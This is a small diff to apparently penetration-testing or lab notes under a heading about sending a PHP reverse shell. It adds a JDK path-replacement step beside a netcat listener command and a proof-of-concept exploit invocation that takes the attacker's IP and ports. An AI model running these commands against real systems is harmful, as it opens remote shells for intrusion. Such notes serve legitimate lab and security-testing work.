@@ -1380,6 +1380,9 @@ Send PHP reverse shell
 
 `replace jdk1.8.0_20/bin/javac with /usr/bin/jdk1.8.0_202/bin/javac`
 
+ `replace jdk1.8.0_20/bin/java with /usr/bin/jdk1.8.0_202/bin/java`
+
+
 `nc -lvp 9001`
 
 `python3 poc.py --userip [YOURIP] --webport [WEBPORT] --lport [YOURPORT]`
